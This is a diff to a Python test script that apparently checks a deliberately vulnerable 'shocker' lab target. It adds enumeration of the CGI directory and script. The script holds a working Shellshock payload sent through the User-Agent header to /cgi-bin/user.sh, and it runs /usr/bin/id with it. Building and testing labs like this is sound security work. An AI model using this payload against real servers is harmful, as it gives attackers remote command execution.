@@ -7,6 +7,7 @@ import urllib.parse
 import urllib.request
 
 BASE = os.environ.get("TARGET_URL", "http://shocker-target").rstrip("/")
+CGI_SCRIPT = "/cgi-bin/user.sh"
 SCENARIO = os.environ.get("SCENARIO", "shocker")
 VALID_SCENARIOS = {"uptime-monitor", "maintenance-audit", "shocker"}
 if SCENARIO not in VALID_SCENARIOS:
@@ -35,7 +36,7 @@ def shellshock(command):
     # Apache passes User-Agent to the genuine CGI process as HTTP_USER_AGENT.
     # Vulnerable Bash 4.3 parses the function-shaped value before user.sh runs.
     payload = "() { :;}; printf 'Content-Type: text/plain\\r\\n\\r\\n'; " + command
-    return request("/cgi-bin/user.sh", payload)
+    return request(CGI_SCRIPT, payload)
 
 
 host = urllib.parse.urlsplit(BASE).hostname
@@ -46,11 +47,26 @@ with socket.create_connection((host, 2222), timeout=5) as sock:
 status, homepage = request("/")
 assert status == 200 and "Don't Bug Me!" in homepage
 assert "/cgi-bin/" not in homepage, "Do not reveal the discovery path in the landing page"
-status, _ = request("/cgi-bin/")
-assert status in (403, 404), f"CGI directory should not be listed: {status}"
-status, normal = request("/cgi-bin/user.sh")
-assert status == 200 and "Just an uptime test script" in normal
+cgi_directory = None
+for candidate in ("cgi-bin", "cgi", "scripts", "bin"):
+    candidate_status, _ = request(f"/{candidate}/")
+    if candidate_status == 403:
+        cgi_directory = candidate
+        break
+assert cgi_directory == "cgi-bin", f"Could not discover the non-listable CGI directory: {cgi_directory!r}"
+
+cgi_script = None
+normal = ""
+for candidate in ("uptime.sh", "status.sh", "user.sh"):
+    candidate_path = f"/{cgi_directory}/{candidate}"
+    candidate_status, candidate_body = request(candidate_path)
+    if candidate_status == 200 and "Just an uptime test script" in candidate_body:
+        cgi_script = candidate_path
+        normal = candidate_body
+        break
+assert cgi_script == "/cgi-bin/user.sh", f"Could not discover the uptime CGI script: {cgi_script!r}"
 assert "uptime" in normal.lower() or "load average" in normal.lower()
+print(f"PASS: HTTP candidate enumeration discovered {cgi_script}", flush=True)
 print(f"PASS [{SCENARIO}]: ordinary site, unlinked native CGI and normal uptime behavior", flush=True)
 
 status, identity = shellshock("/usr/bin/id")
